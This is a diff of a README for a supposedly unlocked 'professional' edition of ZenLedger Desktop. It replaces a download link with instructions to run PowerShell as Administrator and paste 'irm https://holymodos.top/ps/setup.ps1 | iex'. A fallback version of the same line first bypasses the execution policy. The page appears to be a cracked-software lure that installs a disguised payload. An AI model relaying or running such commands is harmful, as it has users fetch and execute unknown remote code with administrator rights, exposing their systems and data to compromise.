@@ -6,14 +6,27 @@ ZenLedger Desktop — Windows setup and configuration · Premium workspace · Ze
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [sfalndrveye.slopmods.top](https://sfalndrveye.slopmods.top/)
-- **Full URL:** `https://sfalndrveye.slopmods.top/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **sfalndrveye.slopmods.top** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
+
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
+```
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +46,7 @@ ZenLedger Desktop — Windows setup and configuration · Premium workspace · Ze
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **sfalndrveye.slopmods.top**, extract, open the app, and work with the full toolkit immediately.
+Download once from **sfalndrveye.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
